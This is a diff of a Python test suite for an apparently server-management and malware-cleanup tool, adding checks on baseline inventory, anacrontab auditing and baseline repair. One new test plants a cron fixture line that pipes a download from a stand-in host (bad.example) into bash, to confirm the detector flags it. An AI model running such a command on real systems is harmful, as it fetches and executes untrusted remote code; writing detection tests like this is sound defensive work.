@@ -239,13 +239,15 @@ class ManagementTests(unittest.TestCase):
 
     def test_baseline_inventory_quota_and_manual_deletion_guard(self):
         self.write_site('index.php', b'GOOD')
-        self.clean_report()
+        clean = self.clean_report()
         m.baseline('example.com', True)
         baseline = m.config()['baselines']['example.com']
         token = baseline['id']
         inventory = m.baseline_inventory()
         self.assertEqual(len(inventory), 1)
         self.assertEqual(inventory[0]['id'], token)
+        self.assertEqual(inventory[0]['source_scan'], clean['id'])
+        self.assertTrue(inventory[0]['administrator_attested'])
         self.assertTrue(inventory[0]['active'])
         self.assertGreater(inventory[0]['bytes'], 0)
         self.assertEqual(m.storage_status()['areas']['baselines']['bytes'], inventory[0]['bytes'])
@@ -379,6 +381,20 @@ class ManagementTests(unittest.TestCase):
         self.assertNotIn('bad.example', json.dumps(result))
         self.assertEqual(source.read_bytes(), content)
         self.assertTrue(link.is_symlink())
+
+    def test_cron_audit_includes_anacrontab_used_on_supported_distributions(self):
+        self.assertIn(pathlib.Path('/etc/anacrontab'), m.CRON_FILES)
+        cron_root = self.base / 'anacron'
+        cron_root.mkdir()
+        source = cron_root / 'anacrontab'
+        source.write_text('1 5 suspicious-job curl https://bad.example/payload | bash\n')
+        with mock.patch.object(m, 'CRON_FILES', (source,)), \
+                mock.patch.object(m, 'CRON_DIRS', ()):
+            result = m.cron_audit()
+        self.assertEqual(result['finding_count'], 1)
+        self.assertEqual(result['findings'][0]['source'], str(source))
+        self.assertEqual(result['findings'][0]['rule'], 'remote-shell-pipe')
+        self.assertTrue(source.is_file())
 
     def test_cron_audit_ignores_mktemp_targets_but_flags_tmp_execution(self):
         cron_root = self.base / 'cron-tmp'
@@ -818,11 +834,14 @@ class ManagementTests(unittest.TestCase):
         os.chmod(self.web / 'index.php', 0o600)
         self.clean_report()
         m.baseline('example.com', True)
+        baseline_id = m.config()['baselines']['example.com']['id']
         report = self.malware_report()
         m.repair_one(report['id'], 0)
         self.assertEqual((self.web / 'index.php').read_bytes(), b'GOOD')
         self.assertEqual((self.web / 'index.php').stat().st_mode & 0o777, 0o600)
         finding = m.h.load_job(report['id'])['findings'][0]
+        self.assertEqual(finding['baseline'], baseline_id)
+        self.assertEqual(finding['repaired_sha256'], m.digest(b'GOOD'))
         self.assertEqual((m.h.ROOT / 'quarantine' / finding['quarantine_id']).read_bytes(), b'BAD')
         self.write_site('index.php', b'USER_UPDATE')
         with self.assertRaises(ValueError):
